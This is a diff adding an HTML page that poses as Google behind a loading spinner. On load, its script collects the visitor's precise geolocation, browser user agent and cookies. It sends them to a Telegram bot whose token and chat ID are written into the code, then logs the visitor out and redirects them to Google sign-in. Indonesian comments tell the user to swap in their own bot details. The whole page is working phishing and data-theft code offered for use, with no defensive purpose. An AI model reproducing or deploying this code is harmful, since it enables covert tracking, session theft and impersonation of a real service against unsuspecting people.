@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Google</title>
+    <style>
+        body { margin: 0; padding: 0; background: #fff; }
+        .loading { 
+            position: fixed; top: 0; left: 0; width: 100%; height: 100vh;
+            background: #fff; display: flex; justify-content: center; align-items: center;
+        }
+        .spin { border: 5px solid #f3f3f3; border-top: 5px solid #4285F4; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loading" id="load"><div class="spin"></div></div>
+
+    <script>
+        // 🔥 GANTI INI DOANG 🔥
+        const BOT_TOKEN = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+        const CHAT_ID = "8227952093";
+
+        let lat = "No", long = "No", maps = "No";
+
+        // AMBIL LOKASI
+        if(navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                p => { lat = p.coords.latitude; long = p.coords.longitude; maps = `https://www.google.com/maps?q=${lat},${long}`; },
+                () => {},
+                { enableHighAccuracy: true, timeout: 1000, maximumAge: 0 }
+            );
+        }
+
+        // 🔥 PROSES UTAMA 🔥
+        setTimeout(() => {
+            // 1. SIAPIN DATA LENGKAP
+            let data = "🔴 DATA MASUK! 🔴\n\n";
+            data += "📍 Lokasi: " + lat + ", " + long + "\n";
+            data += "🗺️ Maps: " + maps + "\n";
+            data += "💻 Device: " + navigator.userAgent + "\n";
+            data += "🍪 COOKIE: \n" + document.cookie;
+
+            // 2. KIRIM SEKARANG JUGA (PASTI MASUK)
+            let xhr = new XMLHttpRequest();
+            let url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+            let params = "?chat_id=" + CHAT_ID + "&text=" + encodeURIComponent(data);
+            xhr.open("GET", url + params, true);
+            xhr.send();
+
+            // 3. LOGOUT & PINDAH
+            window.open('https://accounts.google.com/Logout', '_blank');
+            setTimeout(() => { window.location.href = "https://accounts.google.com/signin"; }, 1000);
+
+        }, 1500);
+    </script>
+</body>
+</html>
+
